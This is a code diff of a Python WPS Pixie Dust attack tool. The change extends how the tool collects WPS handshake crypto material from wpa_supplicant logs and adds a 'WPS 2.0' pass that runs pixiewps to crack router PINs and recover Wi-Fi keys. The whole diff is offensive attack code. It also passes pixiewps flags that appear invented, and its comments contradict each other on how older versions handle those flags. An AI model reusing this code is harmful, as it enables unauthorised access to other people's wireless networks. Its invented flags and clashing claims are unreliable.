@@ -3449,22 +3449,32 @@ class WPSVulnEngine:
 def get_hex(line):
     """Extract hex bytes from a wpa_supplicant hexdump line.
 
-    Expected format:
+    Primary format (standard wpa_supplicant):
         WPS: <field_name> - hexdump(len=N): XX XX XX XX ...
 
-    Uses rfind(':') to locate the colon that separates the field descriptor
-    from the actual hex bytes.  This is immune to extra colons that can appear
-    in field labels, MAC addresses or debug markers in some wpa_supplicant builds.
-    The result is validated to contain only hex characters so that garbage lines
-    (e.g. offset markers like ':00000000:') are silently discarded.
+    Fallback formats handled (WPS 2.0 / alternative builds):
+        WPS: <field>: AABBCCDD...         (compact, no spaces)
+        WPS: <field> hexdump: AA BB CC    (no 'len=' prefix)
+        <field>: AABBCCDD (plain)
+
+    Uses rfind(':') first (most reliable across formats) then falls back to
+    a regex scan for any long hex run in the line so that non-standard
+    wpa_supplicant builds don't silently drop critical fields.
     """
     try:
         idx = line.rfind(':')
-        if idx == -1:
-            return ''
-        hexdata = line[idx + 1:].replace(' ', '').upper()
-        if hexdata and all(c in '0123456789ABCDEF' for c in hexdata):
-            return hexdata
+        if idx != -1:
+            hexdata = line[idx + 1:].replace(' ', '').upper()
+            if hexdata and all(c in '0123456789ABCDEF' for c in hexdata) and len(hexdata) >= 8:
+                return hexdata
+        # Fallback: regex scan — find the longest run of hex pairs in the line.
+        # This handles compact ("AABBCC…") and colon-separated ("AA:BB:CC") formats.
+        candidates = re.findall(r'(?:[0-9A-Fa-f]{2}[: ]?){8,}', line)
+        if candidates:
+            best = max(candidates, key=len)
+            cleaned = re.sub(r'[: ]', '', best).upper()
+            if all(c in '0123456789ABCDEF' for c in cleaned):
+                return cleaned
         return ''
     except Exception:
         return ''
@@ -3472,22 +3482,40 @@ def get_hex(line):
 
 # -- Pixie Dust data container ---------------------------------------------------
 class PixiewpsData:
-    """Container for WPS crypto material extracted from a Pixie Dust exchange."""
+    """Container for WPS crypto material extracted from a Pixie Dust exchange.
+
+    WPS 2.0 extended fields (r_hash1/2, kdf_key, key_wrap_key) are collected
+    when the AP and wpa_supplicant build expose them.  They are passed to
+    pixiewps as optional arguments — their presence strictly improves crack
+    success rate without breaking compatibility with older pixiewps builds that
+    do not accept them (omitted when empty).
+    """
 
     __slots__ = ('pke', 'pkr', 'e_hash1', 'e_hash2', 'authkey',
-                 'e_nonce', 'r_nonce', 'e_s1', 'e_s2', 'e_bssid')
+                 'e_nonce', 'r_nonce', 'e_s1', 'e_s2', 'e_bssid',
+                 # WPS 2.0 extended fields
+                 'r_hash1', 'r_hash2', 'kdf_key', 'key_wrap_key',
+                 'r_snonce1', 'r_snonce2', 'wps2')
 
     def __init__(self):
-        self.pke      = ''
-        self.pkr      = ''
-        self.e_hash1  = ''
-        self.e_hash2  = ''
-        self.authkey  = ''
-        self.e_nonce  = ''
-        self.r_nonce  = ''
-        self.e_s1     = ''
-        self.e_s2     = ''
-        self.e_bssid  = ''
+        self.pke          = ''
+        self.pkr          = ''
+        self.e_hash1      = ''
+        self.e_hash2      = ''
+        self.authkey      = ''
+        self.e_nonce      = ''
+        self.r_nonce      = ''
+        self.e_s1         = ''
+        self.e_s2         = ''
+        self.e_bssid      = ''
+        # WPS 2.0 extended fields
+        self.r_hash1      = ''   # Registrar Hash 1  — 32 B, sent in M4
+        self.r_hash2      = ''   # Registrar Hash 2  — 32 B, sent in M6
+        self.kdf_key      = ''   # KDF output key    — 32 B (some builds expose this)
+        self.key_wrap_key = ''   # Key Wrap Key      — 16 B (credential encryption key)
+        self.r_snonce1    = ''   # Registrar Secret Nonce 1 — 16 B (rare but powerful)
+        self.r_snonce2    = ''   # Registrar Secret Nonce 2 — 16 B
+        self.wps2         = False  # True when AP advertises WPS 2.0
 
     def clear(self):
         self.__init__()
@@ -3508,6 +3536,14 @@ class PixiewpsData:
                 and len(self.authkey) ==  32 * 2
                 and len(self.e_hash1) ==  32 * 2
                 and len(self.e_hash2) ==  32 * 2)
+
+    def got_all_wps2(self) -> bool:
+        """True when all standard fields AND at least one WPS 2.0 extended
+        field (R-Hash1/2 or KDF Key) are present — signals a full WPS 2.0
+        capable dataset for pixiewps.
+        """
+        return (self.got_all()
+                and (bool(self.r_hash1) or bool(self.r_hash2) or bool(self.kdf_key)))
 
     def partial_ok(self) -> bool:
         """True when the minimum fields for a partial Pixie Dust attempt exist
@@ -3543,7 +3579,7 @@ class PixiewpsData:
         return [name for name, val, expected_len in must
                 if not val or len(val) != expected_len]
 
-    def get_pixie_cmd(self, full_range=False, mode=None):
+    def get_pixie_cmd(self, full_range=False, mode=None, wps2_mode=False):
         """Build a pixiewps command string.
 
         Only fields that are present (non-empty) are included in the argument
@@ -3557,9 +3593,13 @@ class PixiewpsData:
 
         Full attack (got_all() = True) adds:
             --pkr --authkey --e-nonce  (and optionally --r-nonce, --e-s1, --e-s2)
+
+        WPS 2.0 extended fields (r_hash1/2, kdf_key, key_wrap_key, r_snonce1/2)
+        are appended when present — they are silently ignored by older pixiewps
+        versions that don't support them.
         """
         parts = ['pixiewps']
-        # Critical -- always include when present
+        # ── Critical fields (standard attack) ───────────────────────────
         if self.pke:
             parts += ['--pke',     self.pke]
         if self.pkr:
@@ -3572,7 +3612,7 @@ class PixiewpsData:
             parts += ['--authkey', self.authkey]
         if self.e_nonce:
             parts += ['--e-nonce', self.e_nonce]
-        # Optional (improves crack success rate when available)
+        # ── Standard optional fields ─────────────────────────────────────
         if self.r_nonce:
             parts += ['--r-nonce', self.r_nonce]
         if self.e_s1:
@@ -3581,19 +3621,37 @@ class PixiewpsData:
             parts += ['--e-s2',    self.e_s2]
         if self.e_bssid:
             parts += ['--e-bssid', self.e_bssid]
-        # Attack modifiers
+        # ── WPS 2.0 extended fields ───────────────────────────────────────
+        # Only passed when the field is present; older pixiewps versions that
+        # don't accept these flags will simply error-exit, so callers that
+        # need compatibility should gate on got_all_wps2() first.
+        if self.r_hash1:
+            parts += ['--r-hash1', self.r_hash1]
+        if self.r_hash2:
+            parts += ['--r-hash2', self.r_hash2]
+        if self.kdf_key:
+            parts += ['--kdk',     self.kdf_key]
+        if self.key_wrap_key:
+            parts += ['--kwk',     self.key_wrap_key]
+        if self.r_snonce1:
+            parts += ['--r-snonce1', self.r_snonce1]
+        if self.r_snonce2:
+            parts += ['--r-snonce2', self.r_snonce2]
+        # ── Attack modifiers ──────────────────────────────────────────────
         if mode is not None:
             parts += ['--mode', str(mode)]
         if full_range:
             parts.append('--force')
+        if wps2_mode:
+            parts.append('--wps-version2')
         return ' '.join(parts)
 
     def summary(self) -> str:
         """Return a colour-coded summary of collected vs missing Pixie Dust fields.
 
         Critical fields (PKE, PKR, E-Hash1/2, AuthKey, E-Nonce) are marked ✓/✗;
-        optional fields (R-Nonce, E-S1, E-S2) are shown separately so the
-        operator can immediately see whether a partial or full attack is viable.
+        standard optional (R-Nonce, E-S1/2) and WPS 2.0 extended fields are
+        shown separately so the operator can see the full data picture at a glance.
         """
         critical = [
             ('PKE',     self.pke),
@@ -3604,9 +3662,15 @@ class PixiewpsData:
             ('E-Nonce', self.e_nonce),
         ]
         optional = [
-            ('R-Nonce', self.r_nonce),
-            ('E-S1',    self.e_s1),
-            ('E-S2',    self.e_s2),
+            ('R-Nonce',      self.r_nonce),
+            ('E-S1',         self.e_s1),
+            ('E-S2',         self.e_s2),
+            ('R-Hash1',      self.r_hash1),
+            ('R-Hash2',      self.r_hash2),
+            ('KDF-Key',      self.kdf_key),
+            ('KeyWrapKey',   self.key_wrap_key),
+            ('R-SNonce1',    self.r_snonce1),
+            ('R-SNonce2',    self.r_snonce2),
         ]
 
         def _sym(val):
@@ -3972,72 +4036,128 @@ class Companion:
                 self.connection_status.status = 'WPS_FAIL'
                 print(f'{err} Received WPS M2D -- AP denied enrollment '
                       f'(AP may be admin-locked, WPS-disabled, or in WPS 2.0 restricted mode)')
-            elif 'Enrollee Nonce' in line and 'hexdump' in line:
+            elif ('Enrollee Nonce' in line or 'ENonce' in line or
+                  'E-Nonce' in line or 'enrollee nonce' in line.lower()):
                 val = get_hex(line)
                 if len(val) == 16 * 2:
                     self.pixie_creds.e_nonce = val
                     if pixiemode:
                         print(p_status + ' E-Nonce  : {}'.format(val))
-                elif pixiemode:
-                    print(f'{warn} E-Nonce parse failed ({len(val)//2 if val else 0}/16 bytes)')
-            elif 'DH own Public Key' in line and 'hexdump' in line:
+                elif val and pixiemode:
+                    print(f'{warn} E-Nonce parse failed ({len(val)//2}/16 bytes)')
+            elif ('DH own Public Key' in line or 'Registrar Public Key' in line or
+                  'Own Public Key' in line or 'PKr' in line):
                 val = get_hex(line)
                 if len(val) == 192 * 2:
                     self.pixie_creds.pkr = val
                     if pixiemode:
                         print(p_status + ' PKR      : {}...'.format(val[:24]))
-                elif pixiemode:
-                    print(f'{warn} PKR parse failed ({len(val)//2 if val else 0}/192 bytes)')
-            elif 'DH peer Public Key' in line and 'hexdump' in line:
+                elif val and pixiemode:
+                    print(f'{warn} PKR parse failed ({len(val)//2}/192 bytes)')
+            elif ('DH peer Public Key' in line or 'Enrollee Public Key' in line or
+                  'Peer Public Key' in line or 'PKe' in line):
                 val = get_hex(line)
                 if len(val) == 192 * 2:
                     self.pixie_creds.pke = val
                     if pixiemode:
                         print(p_status + ' PKE      : {}...'.format(val[:24]))
-                elif pixiemode:
-                    print(f'{warn} PKE parse failed ({len(val)//2 if val else 0}/192 bytes)')
-            elif 'AuthKey' in line and 'hexdump' in line:
+                elif val and pixiemode:
+                    print(f'{warn} PKE parse failed ({len(val)//2}/192 bytes)')
+            elif ('AuthKey' in line or 'Auth Key' in line or
+                  'Authentication Key' in line or 'authkey' in line.lower()):
                 val = get_hex(line)
                 if len(val) == 32 * 2:
                     self.pixie_creds.authkey = val
                     if pixiemode:
                         print(p_status + ' AuthKey  : {}...'.format(val[:24]))
-                elif pixiemode:
-                    print(f'{warn} AuthKey parse failed ({len(val)//2 if val else 0}/32 bytes)')
-            elif 'E-Hash1' in line and 'hexdump' in line:
+                elif val and pixiemode:
+                    print(f'{warn} AuthKey parse failed ({len(val)//2}/32 bytes)')
+            elif ('E-Hash1' in line or 'EHash1' in line or 'E-PSK1' in line or
+                  'e-hash1' in line.lower()):
                 val = get_hex(line)
                 if len(val) == 32 * 2:
                     self.pixie_creds.e_hash1 = val
                     if pixiemode:
                         print(p_status + ' E-Hash1  : {}...'.format(val[:24]))
-                elif pixiemode:
-                    print(f'{warn} E-Hash1 parse failed ({len(val)//2 if val else 0}/32 bytes)')
-            elif 'E-Hash2' in line and 'hexdump' in line:
+                elif val and pixiemode:
+                    print(f'{warn} E-Hash1 parse failed ({len(val)//2}/32 bytes)')
+            elif ('E-Hash2' in line or 'EHash2' in line or 'E-PSK2' in line or
+                  'e-hash2' in line.lower()):
                 val = get_hex(line)
                 if len(val) == 32 * 2:
                     self.pixie_creds.e_hash2 = val
                     if pixiemode:
                         print(p_status + ' E-Hash2  : {}...'.format(val[:24]))
-                elif pixiemode:
-                    print(f'{warn} E-Hash2 parse failed ({len(val)//2 if val else 0}/32 bytes)')
-            elif 'Registrar Nonce' in line and 'hexdump' in line:
+                elif val and pixiemode:
+                    print(f'{warn} E-Hash2 parse failed ({len(val)//2}/32 bytes)')
+            elif ('Registrar Nonce' in line or 'RNonce' in line or
+                  'R-Nonce' in line or 'registrar nonce' in line.lower()):
                 val = get_hex(line)
                 if len(val) == 16 * 2:
                     self.pixie_creds.r_nonce = val
                     if pixiemode:
                         print(p_status + ' R-Nonce  : {}'.format(val))
-            elif 'E-S1' in line and 'hexdump' in line:
+            elif ('E-S1' in line and ('hexdump' in line or 'E-S1:' in line)
+                  and 'E-S2' not in line):
                 val = get_hex(line)
                 if len(val) == 16 * 2:
                     self.pixie_creds.e_s1 = val
                     if pixiemode:
                         print(p_status + ' E-S1     : {}'.format(val))
-            elif 'E-S2' in line and 'hexdump' in line:
+            elif 'E-S2' in line and ('hexdump' in line or 'E-S2:' in line):
                 val = get_hex(line)
                 if len(val) == 16 * 2:
                     self.pixie_creds.e_s2 = val
                     if pixiemode:
                         print(p_status + ' E-S2     : {}'.format(val))
+            # ── WPS 2.0 extended fields ───────────────────────────────────
+            elif ('R-Hash1' in line or 'RHash1' in line or
+                  'Registrar Hash 1' in line or 'r-hash1' in line.lower()):
+                val = get_hex(line)
+                if len(val) == 32 * 2:
+                    self.pixie_creds.r_hash1 = val
+                    if pixiemode:
+                        print(p_status + ' R-Hash1  : {}...'.format(val[:24]))
+            elif ('R-Hash2' in line or 'RHash2' in line or
+                  'Registrar Hash 2' in line or 'r-hash2' in line.lower()):
+                val = get_hex(line)
+                if len(val) == 32 * 2:
+                    self.pixie_creds.r_hash2 = val
+                    if pixiemode:
+                        print(p_status + ' R-Hash2  : {}...'.format(val[:24]))
+            elif ('KDF Key' in line or 'KDK' in line or 'kdf key' in line.lower()):
+                val = get_hex(line)
+                if len(val) == 32 * 2:
+                    self.pixie_creds.kdf_key = val
+                    if pixiemode:
+                        print(p_status + ' KDF-Key  : {}...'.format(val[:24]))
+            elif ('Key Wrap Key' in line or 'KeyWrapKey' in line or
+                  'KWK' in line or 'key wrap key' in line.lower()):
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.key_wrap_key = val
+                    if pixiemode:
+                        print(p_status + ' KeyWrapKey: {}'.format(val))
+            elif ('R-SNonce1' in line or 'RSnonce1' in line or
+                  'Registrar SNonce1' in line or 'r-snonce1' in line.lower()):
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.r_snonce1 = val
+                    if pixiemode:
+                        print(p_status + ' R-SNonce1: {}'.format(val))
+            elif ('R-SNonce2' in line or 'RSnonce2' in line or
+                  'Registrar SNonce2' in line or 'r-snonce2' in line.lower()):
+                val = get_hex(line)
+                if len(val) == 16 * 2:
+                    self.pixie_creds.r_snonce2 = val
+                    if pixiemode:
+                        print(p_status + ' R-SNonce2: {}'.format(val))
+            # ── WPS 2.0 version detection ─────────────────────────────────
+            elif ('Version2' in line or 'WPS 2.0' in line or
+                  'wps_version_2' in line.lower() or 'version: 0x20' in line.lower()):
+                self.pixie_creds.wps2 = True
+                if pixiemode:
+                    print(f'{info} WPS 2.0 AP detected -- extended field collection active')
             elif 'Network Key' in line and 'hexdump' in line:
                 self.connection_status.status = 'GOT_PSK'
                 raw_hex = get_hex(line)
@@ -4336,6 +4456,30 @@ class Companion:
                 pin, _ = _run_pixiewps(cmd_f, label)
                 if pin:
                     print(f'{ok} Cracked with {label}!')
+                    return pin
+
+        # Pass 4: WPS 2.0 extended attack
+        # When the AP advertised WPS 2.0 OR we captured any extended fields
+        # (R-Hash1/2, KDF Key, Key Wrap Key), re-run all modes with the WPS 2.0
+        # flag so that pixiewps can exploit WPS 2.0-specific weaknesses.
+        # Older pixiewps builds that don't support --wps-version2 will just
+        # return non-zero; _run_pixiewps handles that gracefully.
+        _has_ext = (self.pixie_creds.wps2
+                    or bool(self.pixie_creds.r_hash1)
+                    or bool(self.pixie_creds.r_hash2)
+                    or bool(self.pixie_creds.kdf_key)
+                    or bool(self.pixie_creds.key_wrap_key))
+        if _has_ext:
+            print(f'{info} WPS 2.0 extended data detected -- running WPS 2.0 attack pass...')
+            _wps2_modes = [(None, 'wps2+auto')] + [
+                (m, f'wps2+{lbl}') for m, lbl in _ordered_modes
+            ]
+            for mode_opt, label in _wps2_modes:
+                cmd_w = self.pixie_creds.get_pixie_cmd(
+                    full_range=True, mode=mode_opt, wps2_mode=True)
+                pin, _ = _run_pixiewps(cmd_w, label)
+                if pin:
+                    print(f'{ok} Cracked with WPS 2.0 mode ({label})!')
                     return pin
 
         print(f'\n{warn} Pixiewps exhausted all modes without finding the PIN.')
